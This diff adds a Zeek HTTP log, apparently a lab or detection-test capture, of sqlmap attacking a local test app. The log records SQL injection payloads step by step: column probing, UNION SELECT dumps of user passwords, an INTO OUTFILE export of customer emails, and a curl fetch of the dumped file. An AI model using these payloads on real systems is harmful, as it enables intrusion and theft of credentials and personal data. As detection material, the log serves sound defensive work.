@@ -1,0 +1,24 @@
+#separator \x09
+#set_separator	,
+#empty_field	(empty)
+#unset_field	-
+#path	http
+#open	2026-12-18-14-45-02
+#fields	ts	uid	id.orig_h	id.orig_p	id.resp_h	id.resp_p	trans_depth	method	host	uri	referrer	version	user_agent	origin	request_body_len	response_body_len	status_code	status_msg	info_code	info_msg	tags	username	password	proxied	orig_fuids	orig_filenames	orig_mime_types	resp_fuids	resp_filenames	resp_mime_types
+#types	time	string	addr	port	addr	port	count	string	string	string	string	string	string	string	count	count	count	string	count	string	set[enum]	string	string	set[string]	vector[string]	vector[string]	vector[string]	vector[string]	vector[string]	vector[string]
+1797604796.346016	Cm8VH94JRF4ECdIKD2	127.0.0.1	37150	127.0.0.1	8080	1	GET	127.0.0.1:8080	/	-	1.0	Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0	-	0	45	200	OK	-	-	(empty)	-	-	-	-	-	-	Fr5mCC3j0685HXiUm4	-	text/html
+1797604796.655596	CBAjWt10Ni1l9pUY1d	127.0.0.1	37154	127.0.0.1	8080	1	GET	127.0.0.1:8080	/about	-	1.0	Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0	-	0	45	200	OK	-	-	(empty)	-	-	-	-	-	-	FDcDvfKchSWbZ2FC2	-	text/html
+1797604796.967491	CDH5bL1I0J9MhCwhej	127.0.0.1	37164	127.0.0.1	8080	1	GET	127.0.0.1:8080	/news	-	1.0	Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0	-	0	45	200	OK	-	-	(empty)	-	-	-	-	-	-	FN8xqm1OFNU2zNCaV2	-	text/html
+1797604797.278065	C3ugBK1kRPSGoh07N5	127.0.0.1	37166	127.0.0.1	8080	1	GET	127.0.0.1:8080	/contact	-	1.0	Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0	-	0	45	200	OK	-	-	(empty)	-	-	-	-	-	-	FxB0TDKacITn3BtRj	-	text/html
+1797604817.334005	CUtG951jVnZHQCxGn5	127.0.0.1	42224	127.0.0.1	8080	1	POST	127.0.0.1:8080	/login.php	-	1.0	Mozilla/5.0 Firefox/128.0	-	44	0	302	Found	-	-	(empty)	-	-	-	FnOArx3vRdEnbj8Fah	-	text/plain	-	-	-
+1797604817.343303	C9AVe42IuNSktfhMgh	127.0.0.1	42232	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1&Submit=Submit&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	(empty)	-	-	-	-	-	-	FWyzVtJKj48zByZSa	-	text/html
+1797604817.755657	C2roa5xbaVABnZE63	127.0.0.1	42246	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1'&Submit=Submit&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	(empty)	-	-	-	-	-	-	FxWVio2pgPGILkV3qk	-	text/html
+1797604818.164278	CHWalC4PhNmdwqGVN5	127.0.0.1	42254	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1' OR '1'='1&Submit=Submit&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	HTTP::URI_SQLI	-	-	-	-	-	-	FwDKAfHWbiWB4K1H	-	text/html
+1797604818.573885	CcVpoUtEhaNEnYNcj	127.0.0.1	42270	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1' ORDER BY 2-- -&Submit=Submit&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	(empty)	-	-	-	-	-	-	FKynXj1PF3vAbegbN7	-	text/html
+1797604818.986030	C6uu2529Uav6ny5r6c	127.0.0.1	42286	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1' ORDER BY 3-- -&Submit=Submit&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	(empty)	-	-	-	-	-	-	F9l06t36Cd3I7INl9l	-	text/html
+1797604819.394332	CJebd51kFk9Z5QH6bj	127.0.0.1	42300	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1' UNION SELECT 1,2-- -&Submit=Submit&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	HTTP::URI_SQLI	-	-	-	-	-	-	FNsRFh2ifbfMqkMoU1	-	text/html
+1797604819.807232	ClaSi62SWgdfNb0nW2	127.0.0.1	42308	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1' UNION SELECT table_name,2 FROM information_schema.tables-- -&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	HTTP::URI_SQLI	-	-	-	-	-	-	FgvTTB1UttMihvjIib	-	text/html
+1797604820.221629	CFCGhr4oMErgWASlqj	127.0.0.1	42322	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1' UNION SELECT user,password FROM users-- -&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	HTTP::URI_SQLI	-	-	-	-	-	-	FwKbMnCeAzZt6MXOj	-	text/html
+1797604820.632200	CpEInG4cwVuiTODdag	127.0.0.1	42324	127.0.0.1	8080	1	GET	127.0.0.1:8080	/vulnerabilities/sqli/?id=1' UNION SELECT id,email FROM customers INTO OUTFILE '/var/www/html/dump/customers.csv'-- -&x=1	-	1.0	sqlmap/1.8.4#stable (https://sqlmap.org)	-	0	68	200	OK	-	-	HTTP::URI_SQLI	-	-	-	-	-	-	FRxME32NIy5pZFih4a	-	text/html
+1797604822.046655	CNCRar1bBZzmahNQbc	127.0.0.1	42336	127.0.0.1	8080	1	GET	127.0.0.1:8080	/dump/customers.csv	-	1.0	curl/8.10	-	0	21215	200	OK	-	-	(empty)	-	-	-	-	-	-	F3Ldjs2IAwt31iLpP	-	text/plain
+#close	2026-12-18-14-45-02
